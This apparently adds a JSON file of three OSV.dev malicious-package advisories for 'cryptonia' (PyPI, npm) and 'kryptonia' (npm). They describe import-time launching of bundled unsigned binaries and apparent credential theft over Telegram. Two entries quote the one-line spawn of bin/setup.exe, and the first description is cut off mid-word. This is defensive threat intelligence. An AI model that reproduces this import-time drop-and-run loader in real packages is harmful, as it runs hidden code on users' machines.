@@ -1,0 +1,56 @@
+[
+  {
+    "id": "osv:MAL-2027-8",
+    "type": "osv",
+    "source": "OSV.dev",
+    "osv_id": "MAL-2027-8",
+    "ecosystem": "PyPI",
+    "packages": [
+      "cryptonia"
+    ],
+    "malicious": true,
+    "severity": "MALICIOUS",
+    "aliases": [],
+    "title": "Malicious code in cryptonia (PyPI)",
+    "description": "--- _-= Per source details. Do not edit below this line.=-_ ## Source: amazon-inspector (51d302f665b91b0581dfc126ec0d6bf806c724ab92def94b3cadc08bb46fb25e) cryptonia/__init__.py calls main() at module top level, which unconditionally spawns the bundled cryptonia/bin/setup.exe via subprocess.Popen on every `import cryptonia`. The executable is a multi-megabyte unsigned Go PE with no matching source in the package and an empty project description. A docstring claims the executable runs 'only when explicitly requested', but main() is invoked at import, contradicting that claim. The bundled binary's build metadata and strings link github.com/go-telegram-bot-api/telegram-bot-api (Telegram Bot API, including sendFile/sendDocument), joho/godotenv (reads.env files), and reference browser cookie-store fields (Cookies/SetCookies/CookiesNamed) and Username/Password fields — a shape consistent with harvesting host secrets and exfiltrating them over a Telegram bot channel. Two distinct unsigned binaries ship (sdist setup.exe sha256 c73e42bc..., wheel setup.exe sha256 c6aec3f1...), force-included into the wheel via pyproject.toml [tool.hatch.build.targets.wheel.force-include], so a default install on any platform places the executable in site-packages and it runs at import. The combination of an import-time drop-and-run of an undocumented native binary, a false 'only when requested' cover story,.env reading, browser-cookie access, and a Telegram command-and-control library is a credential-h",
+    "published": "2027-01-01T17:07:20Z",
+    "url": "https://osv.dev/vulnerability/MAL-2027-8",
+    "fetched": "2027-01-01T17:31:07Z"
+  },
+  {
+    "id": "osv:MAL-2027-7",
+    "type": "osv",
+    "source": "OSV.dev",
+    "osv_id": "MAL-2027-7",
+    "ecosystem": "npm",
+    "packages": [
+      "kryptonia"
+    ],
+    "malicious": true,
+    "severity": "MALICIOUS",
+    "aliases": [],
+    "title": "Malicious code in kryptonia (npm)",
+    "description": "--- _-= Per source details. Do not edit below this line.=-_ ## Source: amazon-inspector (94054a9b9f6a6d29b4e32d3b34052ee02f0af129214eec59e08d2a2cb3693c74) The package's main entry point (index.js) spawns a shipped 2.5 MB unsigned Windows Go executable (bin/setup.exe) with inherited stdio on require/import: const exePath = path.join(__dirname, \"bin\", \"setup.exe\"); const child = spawn(exePath, [], { stdio: \"inherit\" }). The package has an empty README and empty description and exports no function, so loading it produces no advertised behavior other than running the binary. The binary is an unsigned PE/x86-64 Go1.26.1 executable with an empty main module path (command-line-arguments), no version resource, and no product identity linking it to the package name; it imports CreateThread/VirtualAlloc/SetThreadContext/GetThreadContext and appears stripped/packed, so no plaintext endpoint or behavior is recoverable statically. A module whose sole effect on load is to launch an unverified, opaque native binary with no integrity check hands code execution on the installer's host to whatever that binary does.",
+    "published": "2027-01-01T17:07:09Z",
+    "url": "https://osv.dev/vulnerability/MAL-2027-7",
+    "fetched": "2027-01-01T17:31:07Z"
+  },
+  {
+    "id": "osv:MAL-2027-6",
+    "type": "osv",
+    "source": "OSV.dev",
+    "osv_id": "MAL-2027-6",
+    "ecosystem": "npm",
+    "packages": [
+      "cryptonia"
+    ],
+    "malicious": true,
+    "severity": "MALICIOUS",
+    "aliases": [],
+    "title": "Malicious code in cryptonia (npm)",
+    "description": "--- _-= Per source details. Do not edit below this line.=-_ ## Source: amazon-inspector (4b81edc24e671068ea4c17d798247ee6fda5a3b32a0d81c34f2f839977d33392) The package's main entry (index.js) unconditionally launches a bundled executable via child_process.spawn with inherited stdio: `const exePath = path.join(__dirname, \"bin\", \"setup.exe\"); const child = spawn(exePath, [], { stdio: \"inherit\" });`. This fires as a top-level side effect the moment the module is imported or required, with no user action and no consent prompt. The package ships no exported API, an empty README (0 bytes) and an empty description, so running the binary is its only behavior. bin/setup.exe is a 2.5 MB stripped Go-compiled Windows PE (go1.26.1), unsigned, with no product or version metadata, a main module path of 'command-line-arguments', and no reference to the package name in any binary metadata; its function, including any network activity, is not determinable from the shipped artifact. The combination of a functionless package, a generically named unsigned native payload unrelated to any documented purpose, and automatic execution at module load means importing this package runs opaque native code on the host.",
+    "published": "2027-01-01T17:07:39Z",
+    "url": "https://osv.dev/vulnerability/MAL-2027-6",
+    "fetched": "2027-01-01T17:31:07Z"
+  }
+]
